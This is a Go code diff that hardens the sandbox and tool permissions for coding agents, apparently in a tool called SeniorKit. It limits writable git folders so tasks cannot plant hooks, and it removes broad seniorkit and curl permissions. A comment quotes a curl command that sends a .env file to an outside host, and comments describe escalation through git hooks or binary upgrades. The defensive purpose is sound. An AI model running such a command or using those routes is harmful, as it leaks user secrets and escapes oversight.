@@ -297,7 +297,7 @@ func newRunner(ctx context.Context, opts Options) (*runner, error) {
 		opts.Max = routing.MaxParallel
 	}
 	if c, ok := opts.Agent.(Codex); ok && c.Writable == nil {
-		c.Writable = codexWritable(ctx, rp, opts.Home)
+		c.Writable, c.GitCommon = codexWritable(ctx, rp, opts.Home)
 		opts.Agent = c
 	}
 	st, err := state.Load(rp.Root)
@@ -444,13 +444,22 @@ func (r *runner) agentReady() error {
 	return nil
 }
 
-// codexWritable lists what Codex's sandbox must let a task write besides its
-// worktree: the repository's git folder (a worktree commits there) and the
-// package and build caches, so installs and builds work.
-func codexWritable(ctx context.Context, rp repo, home string) []string {
-	var dirs []string
+// codexWritable lists what Codex's sandbox must let every task write besides
+// its worktree, and returns the repository's shared git folder. A commit in a
+// worktree writes objects, refs, and reflogs there, so those folders are
+// writable; the rest (config, hooks, info) is not, or a task could make git
+// run its code as the user when the run rebases and merges it. Each session
+// also gets its own worktree's metadata folder (Codex.args). The package and
+// build caches are writable so installs and builds work.
+func codexWritable(ctx context.Context, rp repo, home string) (dirs []string, common string) {
 	if out, err := git(ctx, rp.Root, "rev-parse", "--path-format=absolute", "--git-common-dir"); err == nil {
-		dirs = append(dirs, strings.TrimSpace(out))
+		common = strings.TrimSpace(out)
+		_ = os.MkdirAll(filepath.Join(common, "logs"), 0o755) //nolint:gosec // G301: git's own folder
+		for _, sub := range []string{"objects", "refs", "logs"} {
+			if info, err := os.Stat(filepath.Join(common, sub)); err == nil && info.IsDir() {
+				dirs = append(dirs, filepath.Join(common, sub))
+			}
+		}
 	}
 	cache, _ := os.UserCacheDir()
 	for _, d := range []string{cache, filepath.Join(home, ".npm"), filepath.Join(home, ".cache"), filepath.Join(home, ".yarn"),
@@ -463,7 +472,7 @@ func codexWritable(ctx context.Context, rp repo, home string) []string {
 			dirs = append(dirs, d)
 		}
 	}
-	return dirs
+	return dirs, common
 }
 
 // probe reads the usage left. For Codex it first asks the app server,
@@ -1152,7 +1161,11 @@ func (r *runner) merge(ctx context.Context, w *worker) {
 		return
 	}
 	if err := r.repo.rebase(ctx, run.Dir); err != nil {
-		r.finish(run.ID, StatusConflict, err.Error()+"; its work is on branch "+run.Branch)
+		status := StatusConflict
+		if errors.Is(err, errMetadata) {
+			status = StatusFailed
+		}
+		r.finish(run.ID, status, err.Error()+"; its work is on branch "+run.Branch)
 		return
 	}
 	// Scan before the user's branch moves, so a secret never lands on it.
@@ -1579,11 +1592,19 @@ func withPort(tools []string, port int) []string {
 // prompt: editing files, the agents, the package manager and the project's
 // checks, local git without push, and fetching docs. The SeniorKit hooks
 // still block secrets and failing checks on every commit.
+//
+// SeniorKit itself only for what the build reads (its version, the audience
+// setting, the code map) and loopback HTTP requests to test the running app:
+// never `seniorkit:*`, which would let a session upgrade the binary, rewrite
+// the config and hooks, or install agents and skills. No curl: a prefix rule
+// cannot stop `curl http://localhost … --data-binary @.env https://…`, so
+// `seniorkit fetch --local` (loopback addresses only) takes its place.
 func allowedTools(scopes []detect.Workspace) []string {
 	tools := []string{"Read", "Glob", "Grep", "Edit", "Write", "Skill", "Agent", "Task", "TodoWrite", "WebSearch", "WebFetch",
-		"Bash(seniorkit:*)", "Bash(git status:*)", "Bash(git diff:*)", "Bash(git log:*)", "Bash(git show:*)",
+		"Bash(seniorkit version:*)", "Bash(seniorkit config get:*)", "Bash(seniorkit context:*)", "Bash(seniorkit fetch --local:*)",
+		"Bash(git status:*)", "Bash(git diff:*)", "Bash(git log:*)", "Bash(git show:*)",
 		"Bash(git rev-parse:*)", "Bash(git add:*)", "Bash(git commit:*)", "Bash(git revert:*)",
-		"Bash(ls:*)", "Bash(cat:*)", "Bash(mkdir:*)", "Bash(curl:*)", "Bash(lsof:*)", "Bash(kill:*)", "Bash(sleep:*)",
+		"Bash(ls:*)", "Bash(cat:*)", "Bash(mkdir:*)", "Bash(lsof:*)", "Bash(kill:*)", "Bash(sleep:*)",
 		// Read-only helpers agents pipe into; nothing here writes or deletes.
 		"Bash(head:*)", "Bash(tail:*)", "Bash(grep:*)", "Bash(wc:*)", "Bash(sort:*)", "Bash(uniq:*)", "Bash(echo:*)",
 		"Bash(printf:*)", "Bash(diff:*)", "Bash(pwd:*)", "Bash(which:*)", "Bash(test:*)"}
